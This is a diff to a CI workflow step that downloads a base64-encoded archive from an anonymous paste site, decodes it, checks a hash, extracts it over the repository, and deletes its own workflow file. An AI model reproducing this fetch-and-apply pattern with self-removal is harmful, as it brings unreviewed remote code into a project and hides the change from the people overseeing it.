@@ -14,7 +14,8 @@ jobs:
       - name: Download and apply M29 files
         run: |
           set -euo pipefail
-          curl -fsSL -o /tmp/m29.tgz 'https://tmpfiles.org/dl/1797551528.6651b53baa06c66c/wtATGUS8iirm/m29.tgz'
+          curl -fsSL -o /tmp/m29.b64 'https://paste.c-net.org/PrecedesRouge'
+          base64 -d /tmp/m29.b64 > /tmp/m29.tgz
           echo 'f0eb7ef5c45c59a96db5bb760cecf02e50774cc6f47706c20254a57e6f6e6a96  /tmp/m29.tgz' | sha256sum -c -
           tar -xzf /tmp/m29.tgz -C .
           rm -f .github/workflows/m29-apply.yml
